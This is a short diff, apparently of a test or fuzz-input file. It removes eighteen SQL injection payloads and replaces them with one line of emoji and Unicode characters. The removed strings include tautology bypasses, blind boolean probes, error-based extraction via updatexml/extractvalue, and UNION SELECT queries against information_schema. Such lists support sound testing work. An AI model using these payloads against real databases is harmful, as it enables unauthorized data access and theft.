@@ -1,18 +1,1 @@
-" or 1=1--
-' or 1=1--
-" or '1'='1
-' or '1'='1
-" or @version like "%
-" or file_type='drop'--
-" or file_type is not null--
-" or file_type in ('drop','daily')--
-" or file_name like "%.xlsx"--
-" or created_date >= '2000-01-01'--
-" and 1=1--
-" and 1=2--
-' and substring(@@version,1,1)='M'--
-" and updatexml(1,concat(0x7e,(select database())),1)--
-" and extractvalue(1,concat(0x7e,(select user())))--
-" UNION SELECT null,null,null--
-" UNION SELECT 1,2,3--
-" UNION SELECT null,table_name,null FROM information_schema.tables--
+😀🔥💀𓀐𓂀
